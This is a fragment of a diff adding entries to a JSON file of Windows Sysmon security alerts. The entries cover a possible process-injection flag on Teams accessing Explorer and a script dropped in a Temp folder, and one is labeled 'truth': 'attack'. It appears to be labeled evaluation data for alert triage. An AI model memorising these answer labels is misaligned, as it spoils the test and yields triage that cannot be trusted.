+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Users\\user2\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Users\\user2\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe",
+   "grantedAccess": "0x40",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < Teams.exe < UNKNOWN",
+   "commandLine": "\"C:\\Users\\user2\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe\" --system-initiated",
+   "user": "corp\\user2",
+   "parentImage": "C:\\Users\\user2\\AppData\\Local\\Microsoft\\Teams\\Update.exe",
+   "parentCommandLine": "\"C:\\Users\\user2\\AppData\\Local\\Microsoft\\Teams\\Update.exe\" --processStart \"Teams.exe\" --process-start-args \"--system-initiated\"",
+   "grandparentImage": "C:\\Windows\\explorer.exe",
+   "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "UTICA",
+   "Microsoft-Windows-Sysmon/Operational",
+   1009588
+  ],
+  "history": true,
+  "id": "day2-74"
+ },
+ {
+  "truth": "attack",
+  "time": "08:02:45",
+  "computer": "PC-4",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_45ec00wa.kn3.ps1",
+   "image": "C:\\windows\\system32\\wsmprovhost.exe",
+   "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NEWYORK",
+   "Microsoft-Windows-Sysmon/Operational",
+   317822
+  ],
+  "history": true,
+  "id": "day2-75"
+ }
+]
